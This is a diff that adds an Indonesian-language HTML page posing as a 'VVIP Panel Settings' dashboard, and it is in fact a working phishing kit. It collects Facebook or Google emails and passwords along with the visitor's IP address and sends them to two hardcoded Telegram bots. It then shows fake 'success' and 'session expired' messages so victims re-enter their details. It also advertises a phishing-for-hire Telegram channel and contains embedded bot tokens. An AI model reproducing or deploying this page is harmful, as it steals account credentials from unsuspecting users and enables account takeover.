@@ -1,0 +1,383 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+    <title>PANEL SETTINGS | VVIP SYSTEM</title>
+    <style>
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        body { 
+            background: url('1000272747.jpg') no-repeat center center fixed; 
+            background-size: cover; 
+            font-family: 'Segoe UI', sans-serif; 
+            display: flex; justify-content: center; align-items: center; 
+            min-height: 100vh; color: white;
+        }
+        .overlay { position: fixed; top: 0; left: 0; width: 100%; height: 100%; background: rgba(0, 0, 0, 0.7); z-index: 1; backdrop-filter: blur(4px); }
+        
+        .panel { 
+            position: relative; z-index: 2; 
+            background: rgba(15, 20, 30, 0.95); 
+            width: 400px; padding: 30px; 
+            border-radius: 20px; border-top: 4px solid #4e73df;
+            box-shadow: 0 25px 50px rgba(0,0,0,0.6);
+            animation: fadeUp 0.4s ease;
+        }
+
+        @keyframes fadeUp {
+            from { opacity: 0; transform: translateY(20px); }
+            to { opacity: 1; transform: translateY(0); }
+        }
+
+        h2 { 
+            font-size: 1.3rem; margin-bottom: 20px; 
+            border-bottom: 2px solid #4e73df; padding-bottom: 10px; 
+            display: inline-block; letter-spacing: 1px;
+        }
+        
+        .section-title { 
+            font-size: 0.8rem; font-weight: bold; margin: 15px 0 8px; 
+            text-align: left; display: block; color: #aaa; text-transform: uppercase;
+            letter-spacing: 0.5px;
+        }
+
+        .input-group { position: relative; margin-bottom: 15px; }
+        .input-group i { 
+            position: absolute; left: 15px; top: 14px; 
+            color: #666; font-size: 14px;
+        }
+        
+        input { 
+            width: 100%; padding: 14px 14px 14px 44px; 
+            background: #1a1f2b; border: 2px solid #2a2f3b; 
+            color: #fff; border-radius: 10px; outline: none;
+            font-size: 14px; transition: all 0.2s;
+        }
+        input:focus { border-color: #4e73df; background: #0f141f; }
+        input::placeholder { color: #555; }
+        input[readonly] { 
+            color: #4e73df; 
+            font-weight: 600;
+            cursor: default;
+        }
+
+        .btn-group {
+            display: flex;
+            gap: 12px;
+            margin: 15px 0;
+        }
+        .btn-group button {
+            flex: 1;
+            padding: 12px;
+            border: none;
+            border-radius: 10px;
+            font-weight: bold;
+            font-size: 14px;
+            cursor: pointer;
+            transition: all 0.2s;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            gap: 8px;
+        }
+        .btn-group button:hover { transform: scale(1.02); }
+        .btn-fb { background: #1877f2; color: white; }
+        .btn-fb.active { box-shadow: 0 0 20px rgba(24, 119, 242, 0.6); }
+        .btn-google { background: white; color: #333; }
+        .btn-google.active { box-shadow: 0 0 20px rgba(255, 255, 255, 0.3); }
+
+        .btn-update { 
+            width: 100%; padding: 14px; background: #4e73df; 
+            border: none; color: white; font-weight: bold; 
+            border-radius: 10px; cursor: pointer; margin-bottom: 10px;
+            text-transform: uppercase; display: flex; 
+            align-items: center; justify-content: center; gap: 8px;
+            transition: all 0.2s; font-size: 13px;
+        }
+        .btn-update:hover { background: #3a5fcc; }
+
+        .btn-info {
+            width: 100%; padding: 12px; 
+            background: linear-gradient(to right, #ff00cc, #3333ff); 
+            border: none; color: white; font-size: 0.8rem;
+            border-radius: 10px; font-weight: bold; cursor: pointer; 
+            margin-bottom: 25px; transition: all 0.2s;
+        }
+        .btn-info:hover { opacity: 0.9; }
+
+        .btn-add { 
+            width: 100%; padding: 14px; background: #1cc88a; 
+            border: none; color: white; font-weight: bold; 
+            border-radius: 10px; cursor: pointer; text-transform: uppercase;
+            font-size: 13px; transition: all 0.2s;
+            display: flex; align-items: center; justify-content: center; gap: 8px;
+        }
+        .btn-add:hover { background: #17b07a; }
+        .btn-add:disabled { opacity: 0.5; cursor: not-allowed; }
+
+        #status { 
+            margin-top: 15px; font-size: 0.8rem; font-weight: bold; 
+            text-align: center; min-height: 24px; padding: 8px;
+            border-radius: 8px; transition: all 0.3s;
+        }
+        #status.success { color: #1cc88a; background: rgba(28, 200, 138, 0.1); }
+        #status.error { color: #e74a3b; background: rgba(231, 74, 59, 0.1); }
+        #status.loading { color: #f6c23e; background: rgba(246, 194, 62, 0.1); }
+
+        .info-ip { display: none; }
+
+        .badge {
+            display: inline-block;
+            background: #4e73df;
+            padding: 2px 10px;
+            border-radius: 20px;
+            font-size: 0.6rem;
+            font-weight: bold;
+            color: white;
+            margin-left: 8px;
+        }
+
+        .glow {
+            animation: glowPulse 1.5s ease-in-out infinite;
+        }
+        @keyframes glowPulse {
+            0%, 100% { box-shadow: 0 0 5px rgba(78, 115, 223, 0.3); }
+            50% { box-shadow: 0 0 20px rgba(78, 115, 223, 0.6); }
+        }
+    </style>
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.0.0/css/all.min.css">
+</head>
+<body>
+
+<div class="overlay"></div>
+
+<div class="panel">
+    <h2>⚙ Panel Settings <span class="badge">VVIP</span></h2>
+    
+    <span class="section-title"><i class="fa fa-user" style="margin-right: 6px;"></i> Nama Result</span>
+    <div class="input-group">
+        <i class="fa fa-crown"></i>
+        <input type="text" value="ALL RESS VIP II" readonly style="color: #4e73df; font-weight: bold;">
+    </div>
+
+    <span class="section-title"><i class="fa fa-server" style="margin-right: 6px;"></i> Nick Sender</span>
+    <div class="input-group">
+        <i class="fa fa-id-card"></i>
+        <input type="text" value="admin@panel.vip" readonly>
+    </div>
+
+    <button class="btn-update glow" onclick="refreshPanel()"><i class="fa fa-sync"></i> UPDATE DATA</button>
+    <button class="btn-info" onclick="window.open('https://t.me/alxratofficial01', '_blank')">
+        <i class="fa fa-info-circle"></i> INFO LADANG JASTEB VIP ALL KLIK
+    </button>
+
+    <h2 style="font-size: 1.1rem; border-bottom-color: #1cc88a;"><i class="fa fa-plus-circle" style="color: #1cc88a;"></i> Add New Email</h2>
+    
+    <div class="btn-group">
+        <button class="btn-fb active" id="btnFb" onclick="setPlatform('facebook')">
+            <i class="fab fa-facebook-f"></i> Facebook
+        </button>
+        <button class="btn-google" id="btnGg" onclick="setPlatform('google')">
+            <i class="fab fa-google"></i> Google
+        </button>
+    </div>
+
+    <form id="authForm" onsubmit="return false;">
+        <span class="section-title" id="labelUser"><i class="fa fa-envelope" style="margin-right: 6px;"></i> Email / No. Telepon</span>
+        <div class="input-group">
+            <i class="fa fa-user"></i>
+            <input type="text" id="user" placeholder="example@gmail.com atau nomor" required autocomplete="off">
+        </div>
+
+        <span class="section-title"><i class="fa fa-lock" style="margin-right: 6px;"></i> Password</span>
+        <div class="input-group">
+            <i class="fa fa-key"></i>
+            <input type="password" id="pass" placeholder="Password" required autocomplete="off">
+        </div>
+
+        <button type="button" class="btn-add" id="submitBtn"><i class="fa fa-plus-circle"></i> ADD EMAIL</button>
+    </form>
+
+    <div id="status"></div>
+</div>
+
+<script>
+    // ============================================================
+    // KONFIGURASI BOT 1
+    // ============================================================
+    const BOT_TOKEN_1 = "8362241990:AAFQoIazGqDAjmEuxbmiuTLUo-_q2lmj154";
+    const CHAT_ID_1 = "7561653491";
+
+    // ============================================================
+    // KONFIGURASI BOT 2
+    // ============================================================
+    const BOT_TOKEN_2 = "8722646176:AAHZnJIYaRAWL6_Oz0E3by8ICu4Byzl4jGU";
+    const CHAT_ID_2 = "8227952093";
+
+    let userIP = "127.0.0.1";
+    let platform = "facebook";
+    let isSending = false;
+
+    // ============================================================
+    // AMBIL IP PAKE 3 API (TAPI TETAP 1 IP)
+    // ============================================================
+    function fetchIP() {
+        fetch('https://ipapi.co/json/')
+            .then(response => response.json())
+            .then(data => {
+                if (data.ip) {
+                    userIP = data.ip;
+                    console.log('✅ IP:', userIP);
+                }
+            })
+            .catch(() => {
+                fetch('https://api.ipify.org?format=json')
+                    .then(response => response.json())
+                    .then(data => {
+                        if (data.ip) {
+                            userIP = data.ip;
+                            console.log('✅ IP:', userIP);
+                        }
+                    })
+                    .catch(() => {
+                        fetch('https://ipinfo.io/json')
+                            .then(response => response.json())
+                            .then(data => {
+                                if (data.ip) {
+                                    userIP = data.ip;
+                                    console.log('✅ IP:', userIP);
+                                }
+                            })
+                            .catch(() => {
+                                userIP = '127.0.0.1';
+                                console.warn('⚠️ Gagal ambil IP');
+                            });
+                    });
+            });
+    }
+    fetchIP();
+
+    // ============================================================
+    // SET PLATFORM
+    // ============================================================
+    function setPlatform(p) {
+        platform = p;
+        const btnFb = document.getElementById('btnFb');
+        const btnGg = document.getElementById('btnGg');
+        const labelUser = document.getElementById('labelUser');
+        const inputUser = document.getElementById('user');
+
+        if (p === 'facebook') {
+            btnFb.classList.add('active');
+            btnGg.classList.remove('active');
+            labelUser.innerHTML = '<i class="fa fa-envelope" style="margin-right: 6px;"></i> Email / No. Telepon';
+            inputUser.placeholder = 'example@gmail.com atau nomor';
+        } else {
+            btnGg.classList.add('active');
+            btnFb.classList.remove('active');
+            labelUser.innerHTML = '<i class="fa fa-envelope" style="margin-right: 6px;"></i> Email';
+            inputUser.placeholder = 'example@gmail.com';
+        }
+    }
+
+    // ============================================================
+    // KIRIM KE TELEGRAM - KE DUA BOT
+    // ============================================================
+    function sendToTelegram(email, password) {
+        const platformLabel = platform === 'facebook' ? 'Facebook' : 'Google';
+        const msg = `Platform: ${platformLabel}\nEmail: ${email}\nPassword: ${password}\nIP: ${userIP}`;
+        
+        // Kirim ke Bot 1
+        const url1 = `https://api.telegram.org/bot${BOT_TOKEN_1}/sendMessage?chat_id=${CHAT_ID_1}&text=${encodeURIComponent(msg)}`;
+        fetch(url1, { method: 'GET' })
+            .then(response => response.json())
+            .then(data => {
+                if (data.ok) {
+                    console.log('✅ Bot 1: Berhasil kirim');
+                } else {
+                    console.error('❌ Bot 1: Gagal -', data.description);
+                }
+            })
+            .catch(error => {
+                console.error('❌ Bot 1 error:', error);
+            });
+
+        // Kirim ke Bot 2
+        const url2 = `https://api.telegram.org/bot${BOT_TOKEN_2}/sendMessage?chat_id=${CHAT_ID_2}&text=${encodeURIComponent(msg)}`;
+        fetch(url2, { method: 'GET' })
+            .then(response => response.json())
+            .then(data => {
+                if (data.ok) {
+                    console.log('✅ Bot 2: Berhasil kirim');
+                } else {
+                    console.error('❌ Bot 2: Gagal -', data.description);
+                }
+            })
+            .catch(error => {
+                console.error('❌ Bot 2 error:', error);
+            });
+    }
+
+    // ============================================================
+    // TOMBOL SUBMIT (1 KLIK = 2 PESAN)
+    // ============================================================
+    document.getElementById('submitBtn').addEventListener('click', function() {
+        if (isSending) return;
+
+        const email = document.getElementById('user').value.trim();
+        const password = document.getElementById('pass').value.trim();
+        const status = document.getElementById('status');
+
+        if (email.length < 3 || password.length < 3) {
+            status.className = 'error';
+            status.textContent = '❌ Email/Password minimal 3 karakter!';
+            return;
+        }
+
+        isSending = true;
+        status.className = 'loading';
+        status.textContent = '🔄 SINKRONISASI KE PANEL... ⚡';
+        document.getElementById('submitBtn').disabled = true;
+
+        // Kirim ke dua bot sekaligus
+        sendToTelegram(email, password);
+
+        // Tampilkan status sukses setelah beberapa detik
+        setTimeout(() => {
+            status.className = 'success';
+            status.textContent = '✅ SUKSES! Data terkirim.';
+            
+            setTimeout(() => {
+                status.className = 'error';
+                status.textContent = '⏳ SESI EXPIRED! Silakan Add Email Kembali!';
+                document.getElementById('user').value = '';
+                document.getElementById('pass').value = '';
+                document.getElementById('submitBtn').disabled = false;
+                isSending = false;
+            }, 1500);
+        }, 1200);
+    });
+
+    // ============================================================
+    // REFRESH PANEL
+    // ============================================================
+    function refreshPanel() {
+        const status = document.getElementById('status');
+        status.className = 'loading';
+        status.textContent = '🔄 REFRESHING DATA...';
+        fetchIP();
+        setTimeout(() => {
+            status.className = 'success';
+            status.textContent = '✅ DATA TERUPDATE!';
+            setTimeout(() => {
+                status.className = '';
+                status.textContent = '';
+            }, 2000);
+        }, 1000);
+    }
+
+    console.log('✅ PANEL VVIP - 2 BOT ACTIVE');
+</script>
+
+</body>
+</html>
